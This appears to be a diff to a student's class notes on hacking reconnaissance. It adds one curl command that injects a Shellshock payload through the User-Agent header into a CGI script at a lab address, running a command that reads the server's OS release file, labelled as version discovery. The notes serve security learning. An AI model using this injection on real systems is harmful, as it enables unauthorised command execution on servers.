@@ -8,3 +8,6 @@ Reconnaissance in hacking involves investigating a business or organization befo
 
 Rest to be filled after next class (9/10/21)
 ## Tools
+```curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat /etc/redhat-release' bash -s :'' http://10.0.5.23/cgi-bin/status```
+
+Version discovery
